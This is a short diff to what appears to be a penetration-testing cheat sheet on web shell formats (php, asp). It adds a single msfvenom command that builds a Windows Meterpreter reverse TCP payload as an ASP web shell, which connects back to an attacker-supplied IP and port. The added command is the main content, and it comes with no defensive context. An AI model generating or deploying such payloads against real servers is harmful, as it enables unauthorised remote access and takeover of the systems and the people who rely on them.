@@ -47,6 +47,9 @@ php
 asp
 ```
 Can generate with msfvenom.
+
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f asp > shell.asp
+
 ```
 
 asp
